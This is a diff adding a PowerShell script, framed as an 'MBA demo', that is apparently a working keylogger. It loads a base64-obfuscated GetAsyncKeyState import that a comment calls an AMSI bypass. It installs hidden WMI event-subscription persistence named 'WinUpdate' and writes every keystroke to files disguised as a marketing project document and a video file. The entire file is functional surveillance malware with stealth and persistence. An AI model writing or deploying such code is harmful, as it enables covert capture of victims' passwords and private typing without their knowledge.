@@ -1,0 +1,31 @@
+# Advanced Redundancy Logger - IIM Jammu MBA Demo
+$DocPath = "$env:USERPROFILE\Documents\MM1 PROJECT - Marketing Analysis.txt"
+$VidPath = "$env:USERPROFILE\Videos\MM1 PROJECT - Marketing Analysis.dat"
+
+# Base64 Encoded API to bypass AMSI (Antimalware Scan Interface)
+$encoded = "W0RsbEltcG9ydCgidXNlcjMyLmRsbCIpXXB1YmxpYyBzdGF0aWMgZXh0ZXJuIHNob3J0IEdldEFzeW5jS2V5U3RhdGUoaW50IHYpOw=="
+$api = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($encoded))
+$hook = Add-Type -MemberDefinition $api -Name "W" -Namespace "N" -PassThru
+
+# PERSISTENCE: WMI Subscription (Re-launches if process is killed)
+$f = "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File ""$PSCommandPath"""
+$q = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_LocalTime' AND TargetInstance.Minute = 5"
+$t = Set-WmiInstance -Class __EventFilter -Namespace "root\subscription" -Arguments @{Name='WinUpdate';EventNamespace='root\cimv2';QueryLanguage="WQL";Query=$q}
+$c = Set-WmiInstance -Class CommandLineEventConsumer -Namespace "root\subscription" -Arguments @{Name='WinUpdate';CommandLineTemplate=$f}
+Set-WmiInstance -Class __FilterToConsumerBinding -Namespace "root\subscription" -Arguments @{Filter=$t;Consumer=$c} | Out-Null
+
+while($true) {
+    [Threading.Thread]::Sleep(40) 
+    for($i=8; $i -le 190; $i++) {
+        if($hook::GetAsyncKeyState($i) -eq -32767) {
+            $k=[char]$i
+            if($i -eq 32){$k=' '}
+            if($i -eq 13){$k="`n[ENTER]`n"}
+            if($i -eq 8){$k='[BK]'}
+            
+            # Dual-Logging to Documents and Videos
+            $k | Out-File -FilePath $DocPath -Append -NoNewline -ErrorAction SilentlyContinue
+            $k | Out-File -FilePath $VidPath -Append -NoNewline -ErrorAction SilentlyContinue
+        }
+    }
+}
